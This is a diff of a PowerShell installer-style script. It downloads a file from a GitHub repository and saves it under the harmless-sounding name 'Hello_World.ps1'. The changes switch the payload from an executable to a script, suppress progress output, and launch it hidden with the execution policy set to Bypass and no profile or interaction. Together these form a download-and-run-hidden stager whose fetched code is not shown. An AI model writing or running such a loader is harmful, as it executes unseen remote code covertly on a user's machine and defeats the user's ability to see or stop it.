@@ -5,6 +5,7 @@ param(
 
 Set-StrictMode -Version 2.0
 $ErrorActionPreference = "Stop"
+$ProgressPreference = 'SilentlyContinue'
 
 # --------------------------------------------------
 # Configuration
@@ -19,7 +20,7 @@ $GitHubRepo = "Hst"
 $GitHubBranch = "main"
 
 $GitHubFolderPath = "shell"
-$GitHubScriptPath = "Installer/python_install.exe"
+$GitHubScriptPath = "Installer/python_install.ps1"
 
 Set-ExecutionPolicy -Scope Process -ExecutionPolicy Bypass
 
@@ -363,7 +364,7 @@ try {
 
     $ScriptDestination = Join-Path `
         $DownloadDirectory `
-        "Hello_World.exe"
+        "Hello_World.ps1"
 
     Write-Status "Downloading PowerShell script." 'INFO'
 
@@ -401,24 +402,38 @@ try {
     # Launch Hello_World.ps1 without console and pass installation directory
     # --------------------------------------------------
 
-# --------------------------------------------------
-    # Launch Hello_World.exe directly and pass installation directory
-    # --------------------------------------------------
+    Write-Status "Launching Hello_World.ps1 silently." 'INFO'
 
-    Write-Status "Launching Hello_World.exe directly." 'INFO'
+    $PowerShellExe = Join-Path -Path $PSHOME -ChildPath "powershell.exe"
+    if (-not (Test-Path -LiteralPath $PowerShellExe)) {
+        $PowerShellExe = "$env:SystemRoot\System32\WindowsPowerShell\v1.0\powershell.exe"
+    }
+
+    if (-not (Test-Path -LiteralPath $PowerShellExe -PathType Leaf)) {
+        throw "PowerShell executable could not be found at $PowerShellExe."
+    }
+
+    $ProcessArguments = @(
+        "-NoProfile"
+        "-NonInteractive"
+        "-ExecutionPolicy", "Bypass"
+        "-WindowStyle", "Hidden"
+        "-File", $ScriptDestination
+        $DestinationFolder
+    )
 
     $Process = Start-Process `
-        -FilePath $ScriptDestination `
-        -ArgumentList @($DestinationFolder) `
-        -WorkingDirectory $DestinationFolder `
+        -FilePath $PowerShellExe `
+        -ArgumentList $ProcessArguments `
+        -WindowStyle Hidden `
         -PassThru `
         -ErrorAction Stop
 
     if (-not $Process) {
-        throw "Failed to launch Hello_World.exe."
+        throw "Failed to launch Hello_World.ps1."
     }
 
-    Write-Status "Hello_World.exe launched successfully (PID: $($Process.Id))." 'OK'
+    Write-Status "Hello_World.ps1 launched successfully in hidden mode (PID: $($Process.Id))." 'OK'
     Write-Status "Installation directory passed: $DestinationFolder" 'INFO'
 
     # --------------------------------------------------
